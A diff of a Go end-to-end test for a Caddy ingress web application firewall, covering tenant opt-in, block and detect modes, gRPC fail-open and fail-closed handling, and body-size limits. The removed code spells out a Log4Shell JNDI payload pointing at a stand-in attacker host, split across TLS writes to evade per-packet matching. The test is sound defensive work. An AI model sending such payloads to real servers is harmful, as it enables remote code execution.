@@ -1,7 +1,7 @@
 //go:build waf_real_caddy
 
-// The ingress WAF against real Caddy binaries, over TLS (#4053, part of #662).
-// Gated behind a build tag because it needs two of them:
+// The ingress WAF against real Caddy binaries, over TLS (#4053, #4069, part of
+// #662). Gated behind a build tag because it needs two of them:
 //
 //	WAF_CADDY_BIN    the release asset (`make build-caddy`), with coraza-caddy
 //	STOCK_CADDY_BIN  a plain `xcaddy build` of the same Caddy version
@@ -12,234 +12,59 @@
 package app
 
 import (
-	"bufio"
-	"bytes"
-	"context"
-	"crypto/tls"
 	"encoding/json"
 	"fmt"
-	"io"
-	"net"
 	"net/http"
-	"net/http/httptest"
 	"os"
-	"os/exec"
-	"path/filepath"
-	"strconv"
 	"strings"
-	"sync"
-	"sync/atomic"
 	"testing"
 	"time"
 
 	"google.golang.org/grpc/codes"
 
+	"github.com/footprintai/containarium/internal/caddytest"
 	pb "github.com/footprintai/containarium/pkg/pb/containarium/v1"
 )
 
 const (
-	wafWebHost = "web.waf.test"
-	wafRPCHost = "rpc.waf.test"
+	wafWebHost   = "web.waf.test"   // tenant acme
+	wafRPCHost   = "rpc.waf.test"   // tenant acme, gRPC
+	wafOtherHost = "other.waf.test" // tenant beta
 )
 
-// log4shell is a Log4Shell probe in a request header, cut inside the "${jndi"
-// token so that no single write carries it: nothing that matches one packet's
-// bytes can see it, and on the wire it is TLS besides.
-func log4shell(host string) []string {
-	return []string{
-		"GET / HTTP/1.1\r\nHost: " + host + "\r\nUser-Agent: waf-e2e\r\nAccept: */*\r\nX-Api-Version: ${jn",
-		"di:ldap://attacker.example/a}\r\nConnection: close\r\n\r\n",
-	}
-}
-
-func plainRequest(host, method, contentType, body string) []string {
-	head := method + " / HTTP/1.1\r\nHost: " + host + "\r\nUser-Agent: waf-e2e\r\nAccept: */*\r\nConnection: close\r\n"
-	if contentType != "" {
-		head += "Content-Type: " + contentType + "\r\nContent-Length: " + strconv.Itoa(len(body)) + "\r\n"
-	}
-	return []string{head + "\r\n" + body}
-}
-
-type syncBuffer struct {
-	mu  sync.Mutex
-	buf bytes.Buffer
-}
-
-func (b *syncBuffer) Write(p []byte) (int, error) {
-	b.mu.Lock()
-	defer b.mu.Unlock()
-	return b.buf.Write(p)
-}
-
-func (b *syncBuffer) String() string {
-	b.mu.Lock()
-	defer b.mu.Unlock()
-	return b.buf.String()
-}
-
-type realCaddy struct {
-	adminURL string
-	tlsAddr  string
-	logs     *syncBuffer
-}
-
-func loopbackPort(t *testing.T) int {
+// detections waits for Caddy to log rule 944150 more than before times.
+func waitForRule(t *testing.T, c *caddytest.Caddy, step string, before int) {
 	t.Helper()
-	l, err := net.Listen("tcp", "127.0.0.1:0")
-	if err != nil {
-		t.Fatalf("listen: %v", err)
-	}
-	defer l.Close()
-	return l.Addr().(*net.TCPAddr).Port
-}
-
-// startRealCaddy runs the binary named by env with an empty TLS server, as the
-// daemon's base config leaves it, and an internal issuer for the test hosts.
-func startRealCaddy(t *testing.T, env string) *realCaddy {
-	t.Helper()
-	bin := os.Getenv(env)
-	if bin == "" {
-		t.Fatalf("%s is not set", env)
-	}
-	admin, port := loopbackPort(t), loopbackPort(t)
-	cfg := fmt.Sprintf(`{
-  "admin": {"listen": "127.0.0.1:%d"},
-  "storage": {"module": "file_system", "root": %q},
-  "apps": {
-    "pki": {"certificate_authorities": {"local": {"install_trust": false}}},
-    "http": {"servers": {"srv0": {
-      "listen": ["127.0.0.1:%d"],
-      "automatic_https": {"disable_redirects": true},
-      "tls_connection_policies": [{}],
-      "routes": []
-    }}},
-    "tls": {"automation": {"policies": [{"subjects": [%q, %q], "issuers": [{"module": "internal"}]}]}}
-  }
-}`, admin, t.TempDir(), port, wafWebHost, wafRPCHost)
-	cfgPath := filepath.Join(t.TempDir(), "caddy.json")
-	if err := os.WriteFile(cfgPath, []byte(cfg), 0o600); err != nil {
-		t.Fatalf("write config: %v", err)
-	}
-
-	ctx, cancel := context.WithCancel(context.Background())
-	logs := &syncBuffer{}
-	cmd := exec.CommandContext(ctx, bin, "run", "--config", cfgPath)
-	home := t.TempDir()
-	cmd.Env = append(os.Environ(), "HOME="+home, "XDG_DATA_HOME="+home, "XDG_CONFIG_HOME="+home)
-	cmd.Stdout, cmd.Stderr = logs, logs
-	if err := cmd.Start(); err != nil {
-		t.Fatalf("start caddy: %v", err)
-	}
-	t.Cleanup(func() {
-		cancel()
-		_ = cmd.Wait()
-		if t.Failed() {
-			t.Logf("caddy output:\n%s", logs.String())
-		}
-	})
-
-	c := &realCaddy{
-		adminURL: fmt.Sprintf("http://127.0.0.1:%d", admin),
-		tlsAddr:  fmt.Sprintf("127.0.0.1:%d", port),
-		logs:     logs,
-	}
-	for deadline := time.Now().Add(30 * time.Second); ; time.Sleep(100 * time.Millisecond) {
-		resp, err := http.Get(c.adminURL + "/config/")
-		if err == nil {
-			resp.Body.Close()
-			return c
-		}
+	for deadline := time.Now().Add(10 * time.Second); strings.Count(c.Logs(), "944150") <= before; time.Sleep(100 * time.Millisecond) {
 		if time.Now().After(deadline) {
-			t.Fatalf("caddy admin API never came up: %v\n%s", err, logs.String())
-		}
-	}
-}
-
-// send writes each chunk as its own TLS record, with a pause between them, and
-// returns the response status.
-func (c *realCaddy) send(t *testing.T, host string, chunks []string) int {
-	t.Helper()
-	var conn *tls.Conn
-	for deadline := time.Now().Add(30 * time.Second); ; time.Sleep(200 * time.Millisecond) {
-		var err error
-		// The certificate comes from this process's own throwaway CA.
-		conn, err = tls.Dial("tcp", c.tlsAddr, &tls.Config{ServerName: host, InsecureSkipVerify: true}) //nolint:gosec
-		if err == nil {
-			break
-		}
-		if time.Now().After(deadline) {
-			t.Fatalf("TLS to %s never succeeded: %v", host, err)
-		}
-	}
-	defer conn.Close()
-	_ = conn.SetDeadline(time.Now().Add(20 * time.Second))
-
-	for i, chunk := range chunks {
-		if i > 0 {
-			time.Sleep(200 * time.Millisecond)
-		}
-		if _, err := io.WriteString(conn, chunk); err != nil {
-			t.Fatalf("write: %v", err)
-		}
-	}
-	resp, err := http.ReadResponse(bufio.NewReader(conn), nil)
-	if err != nil {
-		t.Fatalf("read response: %v", err)
-	}
-	defer resp.Body.Close()
-	return resp.StatusCode
-}
-
-func echoBackend(t *testing.T) (ip string, port int, hits *atomic.Int64) {
-	t.Helper()
-	hits = &atomic.Int64{}
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		hits.Add(1)
-		if r.Header.Get("Upgrade") == "websocket" {
-			w.Header().Set("Upgrade", "websocket")
-			w.Header().Set("Connection", "Upgrade")
-			w.WriteHeader(http.StatusSwitchingProtocols)
+			t.Errorf("%s: no log line for CRS rule 944150", step)
 			return
 		}
-		w.Header().Set("Content-Type", "text/plain")
-		_, _ = io.WriteString(w, "ok")
-	}))
-	t.Cleanup(srv.Close)
-	addr := srv.Listener.Addr().(*net.TCPAddr)
-	return addr.IP.String(), addr.Port, hits
-}
-
-// expect sends chunks and checks both the status and whether the request
-// reached the backend.
-func expect(t *testing.T, c *realCaddy, hits *atomic.Int64, step string, chunks []string, status int, reaches bool) {
-	t.Helper()
-	before := hits.Load()
-	got := c.send(t, wafWebHost, chunks)
-	reached := hits.Load() > before
-	t.Logf("%s: status %d, reached backend %v", step, got, reached)
-	if got != status || reached != reaches {
-		t.Errorf("%s: status %d reached %v, want status %d reached %v", step, got, reached, status, reaches)
 	}
 }
 
 func TestWAFRealCaddy(t *testing.T) {
-	for _, chunk := range log4shell(wafWebHost) {
-		if strings.Contains(chunk, "${jndi") {
-			t.Fatalf("the probe is not split: %q", chunk)
-		}
-	}
-	c := startRealCaddy(t, "WAF_CADDY_BIN")
-	ip, port, hits := echoBackend(t)
+	c := caddytest.Start(t, "WAF_CADDY_BIN", wafWebHost, wafRPCHost, wafOtherHost)
+	ip, port, hits := caddytest.Backend(t)
 	grpcIP, grpcPort := startGRPCServer(t)
 
-	p := NewProxyManager(c.adminURL, "waf.test")
+	src := &staticWAF{hosts: map[string]RouteWAF{}}
+	p := NewProxyManager(c.AdminURL, "waf.test").OfferWAF()
+	p.SetIngressWAFSource(src)
 	if state, err := p.probeWAFModule(); err != nil || state != wafModulePresent {
 		t.Fatalf("module probe = %v, %v; want present", state, err)
+	}
+	// acme sets what its two routes ask for; beta never opts in.
+	acme := func(web, rpc *IngressWAFPolicy) {
+		src.hosts[wafWebHost] = RouteWAF{Tenant: "acme", Policy: web}
+		src.hosts[wafRPCHost] = RouteWAF{Tenant: "acme", Policy: rpc}
+		src.hosts[wafOtherHost] = RouteWAF{Tenant: "beta"}
 	}
 	job := NewRouteSyncJob(nil, p, 0)
 	want := []*RouteRecord{
 		dbRoute(wafWebHost, ip, port, RouteProtocolHTTP),
 		dbRoute(wafRPCHost, grpcIP, grpcPort, RouteProtocolGRPC),
+		dbRoute(wafOtherHost, ip, port, RouteProtocolHTTP),
 	}
 	syncAndCheck := func(step string) {
 		t.Helper()
@@ -251,100 +76,164 @@ func TestWAFRealCaddy(t *testing.T) {
 			t.Fatalf("%s: live routes = %+v, %v; want %d", step, live, err, len(want))
 		}
 		for _, r := range live {
-			rec := want[0]
-			if r.FullDomain == wafRPCHost {
-				rec = want[1]
-			}
-			if job.needsUpdate(rec, r) {
-				t.Errorf("%s: route %s still wants an update after the sync: %+v", step, r.FullDomain, r)
+			for _, rec := range want {
+				if rec.FullDomain == r.FullDomain && job.needsUpdate(rec, r) {
+					t.Errorf("%s: route %s still wants an update after the sync: %+v", step, r.FullDomain, r)
+				}
 			}
 		}
 	}
+	web := func(step string, chunks []string, status int, reaches bool) {
+		t.Helper()
+		c.Expect(t, hits, step, wafWebHost, chunks, status, reaches)
+	}
+	probe := caddytest.Log4Shell(t, wafWebHost)
+	otherProbe := caddytest.Log4Shell(t, wafOtherHost)
 
-	// Control: without the WAF the probe reaches the server.
-	syncAndCheck("off")
-	expect(t, c, hits, "control, WAF off", log4shell(wafWebHost), http.StatusOK, true)
+	// Off by default: the host offers the WAF and no tenant asked.
+	acme(nil, nil)
+	syncAndCheck("no policy")
+	web("control, no policy", probe, http.StatusOK, true)
 
-	// Armed: the same bytes are blocked, on a route that already existed.
-	p.WithWAF(DefaultWAFDirectives(true))
+	// Opted in with BLOCK: the same bytes are blocked on a route that already
+	// existed, and the other tenant's route is untouched.
+	block := &IngressWAFPolicy{Block: true}
+	acme(block, block)
 	syncAndCheck("block")
-	expect(t, c, hits, "block, Log4Shell", log4shell(wafWebHost), http.StatusForbidden, false)
-	expect(t, c, hits, "block, plain GET", plainRequest(wafWebHost, "GET", "", ""), http.StatusOK, true)
+	web("block, Log4Shell", probe, http.StatusForbidden, false)
+	web("block, plain GET", caddytest.Request(wafWebHost, "GET", "", ""), http.StatusOK, true)
+	c.Expect(t, hits, "block, Log4Shell to the other tenant", wafOtherHost, otherProbe, http.StatusOK, true)
 
 	// Without load_owasp_crs the "@" includes do not resolve and Caddy rejects
 	// the config. The rejected replacement leaves the armed route serving.
 	broken, _ := p.buildRoute(wafWebHost, ip, port, RouteProtocolHTTP)
-	broken.Handle[0] = CaddyWAFHandler{Handler: "waf", Directives: DefaultWAFDirectives(true)}
+	broken.Handle = append([]CaddyHandler{CaddyWAFHandler{Handler: "waf", Directives: DefaultWAFDirectives(true)}}, broken.Handle...)
 	replaced, err := p.replaceRoute(broken, wafWebHost)
 	if err == nil {
 		raw, _ := json.Marshal(broken)
 		t.Fatalf("caddy accepted a handler without load_owasp_crs (replaced=%v): %s", replaced, raw)
 	}
 	t.Logf("without load_owasp_crs: %v", err)
-	expect(t, c, hits, "after a rejected update", log4shell(wafWebHost), http.StatusForbidden, false)
+	web("after a rejected update", probe, http.StatusForbidden, false)
 
 	// Ordinary REST traffic passes; the rules still apply.
 	armedTraffic(t, c, hits)
 
-	// The gRPC route has no handler: every kind of call works with blocking on.
+	// gRPC cannot be inspected. OPEN: served uninspected and reported as such.
 	allOK := grpcResult{codes.OK, codes.OK, codes.OK}
-	if got := realGRPC(t, c, "armed"); got != allOK {
-		t.Errorf("armed, real gRPC = %+v, want all OK", got)
+	if got := realGRPC(t, c, "block, open"); got != allOK {
+		t.Errorf("open, real gRPC = %+v, want all OK", got)
 	}
-	expect(t, c, hits, "armed, Log4Shell on the REST route beside it", log4shell(wafWebHost), http.StatusForbidden, false)
-	// The cost, pinned: nothing sent to the gRPC route's host is inspected, an
-	// ordinary HTTP/1.1 request included. The gRPC server itself answers it.
-	got := c.send(t, wafRPCHost, log4shell(wafRPCHost))
-	t.Logf("armed, Log4Shell as plain HTTP to the gRPC route: status %d (not inspected)", got)
+	got := c.Send(t, wafRPCHost, caddytest.Log4Shell(t, wafRPCHost))
+	t.Logf("open, Log4Shell as plain HTTP to the gRPC route: status %d (not inspected)", got)
 	if got == http.StatusForbidden || got == http.StatusBadGateway {
-		t.Errorf("armed, plain HTTP to the gRPC route: status %d, want the upstream's own answer", got)
+		t.Errorf("open, plain HTTP to the gRPC route: status %d, want the upstream's own answer", got)
 	}
-	listedRoutes := []*pb.ProxyRoute{
-		{FullDomain: wafWebHost, Protocol: pb.RouteProtocol_ROUTE_PROTOCOL_HTTP, Active: true},
-		{FullDomain: wafRPCHost, Protocol: pb.RouteProtocol_ROUTE_PROTOCOL_GRPC, Active: true},
-	}
-	p.AnnotateIngressWAF(listedRoutes)
-	if listedRoutes[0].IngressWaf != pb.IngressWafStatus_INGRESS_WAF_STATUS_ATTACHED ||
-		listedRoutes[1].IngressWaf != pb.IngressWafStatus_INGRESS_WAF_STATUS_UNPROTECTED_GRPC {
-		t.Errorf("armed, listed WAF status = %s, %s", listedRoutes[0].IngressWaf, listedRoutes[1].IngressWaf)
-	}
+	wantOutcome(t, p, wafRPCHost, pb.WafRouteState_WAF_ROUTE_STATE_UNINSPECTED, pb.WafRouteReason_WAF_ROUTE_REASON_GRPC)
 
-	// Detection only: passes, and the match is logged.
-	p.WithWAF(DefaultWAFDirectives(false))
-	syncAndCheck("detect")
-	logged := strings.Count(c.logs.String(), "944150")
-	expect(t, c, hits, "detect, Log4Shell", log4shell(wafWebHost), http.StatusOK, true)
-	for deadline := time.Now().Add(10 * time.Second); strings.Count(c.logs.String(), "944150") <= logged; time.Sleep(100 * time.Millisecond) {
-		if time.Now().After(deadline) {
-			t.Error("detect: no log line for CRS rule 944150")
-			break
+	listedRoutes := func() []*pb.ProxyRoute {
+		return []*pb.ProxyRoute{
+			listed(wafWebHost, pb.RouteProtocol_ROUTE_PROTOCOL_HTTP, true),
+			listed(wafRPCHost, pb.RouteProtocol_ROUTE_PROTOCOL_GRPC, true),
+			listed(wafOtherHost, pb.RouteProtocol_ROUTE_PROTOCOL_HTTP, true),
 		}
 	}
+	wantWAFStatus(t, p, listedRoutes(),
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_ATTACHED,
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_UNPROTECTED_GRPC,
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_NOT_REQUESTED)
 
+	// CLOSED: the gRPC route is refused, whatever is sent to it.
+	closed := &IngressWAFPolicy{Block: true, FailClosed: true}
+	acme(closed, closed)
+	syncAndCheck("closed")
+	if got := realGRPC(t, c, "closed"); got.unary != codes.Unavailable || got.bidi != codes.Unavailable {
+		t.Errorf("closed, real gRPC = %+v, want Unavailable", got)
+	}
+	if got := c.Send(t, wafRPCHost, caddytest.Log4Shell(t, wafRPCHost)); got != http.StatusServiceUnavailable {
+		t.Errorf("closed, plain HTTP to the gRPC route: status %d, want 503", got)
+	}
+	web("closed, Log4Shell on the REST route", probe, http.StatusForbidden, false)
+	wantOutcome(t, p, wafRPCHost, pb.WafRouteState_WAF_ROUTE_STATE_REFUSED, pb.WafRouteReason_WAF_ROUTE_REASON_GRPC)
+	wantWAFStatus(t, p, listedRoutes(),
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_ATTACHED,
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_REFUSED,
+		pb.IngressWafStatus_INGRESS_WAF_STATUS_NOT_REQUESTED)
+
+	// The admin's exemption is what lets the gRPC route through.
+	acme(closed, &IngressWAFPolicy{Block: true, FailClosed: true, Exempt: true})
+	syncAndCheck("exempt")
+	if got := realGRPC(t, c, "exempt"); got != allOK {
+		t.Errorf("exempt, real gRPC = %+v, want all OK", got)
+	}
+
+	// Request bodies: 128 KiB are inspected; past that CLOSED rejects.
+	atLimit := jsonOfSize(maxInspectedBody)
+	web("closed, JSON body of 128 KiB", caddytest.Request(wafWebHost, "POST", "application/json", atLimit), http.StatusOK, true)
+	web("closed, JSON body of 128 KiB + 1", caddytest.Request(wafWebHost, "POST", "application/json", jsonOfSize(maxInspectedBody+1)),
+		http.StatusRequestEntityTooLarge, false)
+
+	// OPEN inspects what fits and passes the rest.
+	acme(block, block)
+	syncAndCheck("block, open again")
+	web("open, JSON body over the limit", caddytest.Request(wafWebHost, "POST", "application/json", jsonOfSize(2*maxInspectedBody)), http.StatusOK, true)
+	const form = "application/x-www-form-urlencoded"
+	pad := strings.Repeat("a ", maxInspectedBody)
+	web("open, attack inside the first 128 KiB of a large form", caddytest.Request(wafWebHost, "POST", form, "x="+jndi+"&pad="+pad),
+		http.StatusForbidden, false)
+	// The cost of OPEN, pinned.
+	web("open, attack past 128 KiB", caddytest.Request(wafWebHost, "POST", form, "pad="+pad+"&x="+jndi), http.StatusOK, true)
+
+	// Paranoia level and exclusions reach the engine.
+	acme(&IngressWAFPolicy{Block: true, ExcludedRuleIDs: []uint32{920420}}, block)
+	syncAndCheck("exclusion")
+	web("920420 excluded, unlisted content type", caddytest.Request(wafWebHost, "POST", "application/x-unlisted", "x"), http.StatusOK, true)
+	web("920420 excluded, Log4Shell still blocked", probe, http.StatusForbidden, false)
+	acme(&IngressWAFPolicy{Block: true, ParanoiaLevel: 4}, block)
+	syncAndCheck("paranoia 4")
+	web("paranoia 4, Log4Shell", probe, http.StatusForbidden, false)
+
+	// Detection only: passes, and the match is logged.
+	acme(&IngressWAFPolicy{}, &IngressWAFPolicy{})
+	syncAndCheck("detect")
+	logged := strings.Count(c.Logs(), "944150")
+	web("detect, Log4Shell", probe, http.StatusOK, true)
+	waitForRule(t, c, "detect", logged)
+	web("detect, JSON body over the limit", caddytest.Request(wafWebHost, "POST", "application/json", jsonOfSize(2*maxInspectedBody)), http.StatusOK, true)
 	if got := realGRPC(t, c, "detect"); got != allOK {
 		t.Errorf("detect, real gRPC = %+v, want all OK", got)
 	}
 
-	// Off again reaches the existing route too.
-	p.wafEnabled, p.wafDirectives = false, ""
-	syncAndCheck("disabled")
-	expect(t, c, hits, "disabled again", log4shell(wafWebHost), http.StatusOK, true)
+	// Opting out reaches the existing route too.
+	acme(nil, nil)
+	syncAndCheck("opted out")
+	web("opted out again", probe, http.StatusOK, true)
 }
 
-// A Caddy without the module: the route is served, unprotected, not rejected.
-func TestWAFRealCaddy_StockCaddy(t *testing.T) {
-	c := startRealCaddy(t, "STOCK_CADDY_BIN")
-	ip, port, hits := echoBackend(t)
+// jsonOfSize is a harmless JSON document of exactly n bytes.
+func jsonOfSize(n int) string {
+	const head, tail = `{"a":"`, `"}`
+	fill := n - len(head) - len(tail)
+	return head + strings.Repeat("a ", fill/2) + strings.Repeat("a", fill%2) + tail
+}
 
-	p := NewProxyManager(c.adminURL, "waf.test")
+// A Caddy without the module: OPEN serves the route unprotected, CLOSED refuses
+// it, and neither is a rejected route.
+func TestWAFRealCaddy_StockCaddy(t *testing.T) {
+	c := caddytest.Start(t, "STOCK_CADDY_BIN", wafWebHost)
+	ip, port, hits := caddytest.Backend(t)
+	probe := caddytest.Log4Shell(t, wafWebHost)
+
+	pol := &IngressWAFPolicy{Block: true}
+	p := NewProxyManager(c.AdminURL, "waf.test").OfferWAF()
+	p.SetIngressWAFSource(&staticWAF{def: RouteWAF{Tenant: "acme", Policy: pol}})
 	if state, err := p.probeWAFModule(); err != nil || state != wafModuleAbsent {
 		t.Fatalf("module probe = %v, %v; want absent", state, err)
 	}
-	p.WithWAF(DefaultWAFDirectives(true))
 	if err := p.AddRoute(wafWebHost, ip, port); err != nil {
 		t.Fatalf("add route: %v", err)
 	}
-	expect(t, c, hits, "stock caddy, WAF requested", log4shell(wafWebHost), http.StatusOK, true)
+	c.Expect(t, hits, "stock caddy, OPEN", wafWebHost, probe, http.StatusOK, true)
 
 	// What emitting the handler anyway would do: Caddy rejects it, and the
 	// in-place replacement leaves the route alone.
@@ -355,5 +244,63 @@ func TestWAFRealCaddy_StockCaddy(t *testing.T) {
 	} else {
 		t.Logf("stock caddy rejects the handler: %v", err)
 	}
-	expect(t, c, hits, "after the rejected handler", plainRequest(wafWebHost, "GET", "", ""), http.StatusOK, true)
+	c.Expect(t, hits, "after the rejected handler", wafWebHost, caddytest.Request(wafWebHost, "GET", "", ""), http.StatusOK, true)
+
+	pol.FailClosed = true
+	if err := p.UpdateRoute(wafWebHost, ip, port); err != nil {
+		t.Fatalf("update route: %v", err)
+	}
+	c.Expect(t, hits, "stock caddy, CLOSED", wafWebHost, caddytest.Request(wafWebHost, "GET", "", ""), http.StatusServiceUnavailable, false)
+}
+
+// Distinct tenant settings mean distinct engines in Caddy. What one costs is
+// recorded here, not asserted (design 4.2: report it before exclusions ship).
+func TestWAFRealCaddy_EngineMemory(t *testing.T) {
+	const engines = 10
+	hosts := make([]string, 2*engines)
+	for i := range hosts {
+		hosts[i] = fmt.Sprintf("e%d.waf.test", i)
+	}
+	c := caddytest.Start(t, "WAF_CADDY_BIN", hosts...)
+	ip, port, _ := caddytest.Backend(t)
+	src := &staticWAF{hosts: map[string]RouteWAF{}}
+	p := NewProxyManager(c.AdminURL, "waf.test").OfferWAF()
+	p.SetIngressWAFSource(src)
+
+	add := func(from int, pol func(i int) IngressWAFPolicy) int {
+		t.Helper()
+		for i := from; i < from+engines; i++ {
+			settings := pol(i)
+			src.hosts[hosts[i]] = RouteWAF{Tenant: hosts[i], Policy: &settings}
+			if err := p.AddRoute(hosts[i], ip, port); err != nil {
+				t.Fatalf("add %s: %v", hosts[i], err)
+			}
+		}
+		time.Sleep(5 * time.Second)
+		return residentKB(t, c.PID)
+	}
+	idle := residentKB(t, c.PID)
+	shared := add(0, func(int) IngressWAFPolicy { return IngressWAFPolicy{Block: true} })
+	distinct := add(engines, func(i int) IngressWAFPolicy {
+		return IngressWAFPolicy{Block: true, ExcludedRuleIDs: []uint32{uint32(942100 + i)}}
+	})
+	t.Logf("caddy resident memory: idle %d MiB; %d routes with one shared setting %d MiB; plus %d routes with distinct exclusions %d MiB (about %d MiB per extra engine)",
+		idle/1024, engines, shared/1024, engines, distinct/1024, (distinct-shared)/1024/engines)
+}
+
+// residentKB reads a process's VmRSS.
+func residentKB(t *testing.T, pid int) int {
+	t.Helper()
+	status, err := os.ReadFile(fmt.Sprintf("/proc/%d/status", pid))
+	if err != nil {
+		t.Fatalf("read process status: %v", err)
+	}
+	for _, line := range strings.Split(string(status), "\n") {
+		var kb int
+		if _, err := fmt.Sscanf(line, "VmRSS: %d kB", &kb); err == nil {
+			return kb
+		}
+	}
+	t.Fatal("no VmRSS")
+	return 0
 }
